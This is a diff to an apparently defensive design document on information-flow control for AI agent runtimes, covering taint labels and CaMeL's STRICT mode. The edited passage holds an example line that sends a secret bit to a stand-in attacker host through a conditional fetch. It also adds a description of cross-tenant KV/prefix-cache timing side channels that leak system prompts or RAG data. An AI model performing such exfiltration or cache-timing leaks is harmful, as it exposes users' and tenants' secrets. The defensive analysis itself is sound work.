@@ -47,7 +47,7 @@ When an agent runtime uses **taint tracking**, touching an untrusted page stains
 label(A + B) = ( max_confidentiality(A, B),  min_integrity(A, B) )
 ```
 
-**Important subtlety:** Data can also leak via **control flow** (`if secret_bit == 1: fetch("attacker.invalid/1")`). In `CaMeL` (§6.4 & §7, `arXiv:2503.18813`), standard data tracking alone misses conditional leaks; **STRICT mode** propagates dependencies from conditionals too, though residual timing and side channels remain hard to eliminate completely.
+**Important subtlety:** Data can also leak via **control flow** (`if secret_bit == 1: fetch("attacker.invalid/1")`) or **microarchitectural/cache side channels** — notably **cross-tenant LLM KV-cache / prefix-cache sharing**, where timing differences leak another tenant's secret system prompt or RAG prefix (`never share KV/prefix-cache blocks across tenants or ACL tiers`, `D15`, `M04`). In `CaMeL` (§6.4 & §7, `arXiv:2503.18813`), standard data tracking alone misses conditional leaks; **STRICT mode** propagates dependencies from conditionals too, though timing channels require physical isolation.
 
 ### 3 · Declassification & endorsement (how real apps still stay useful)
 
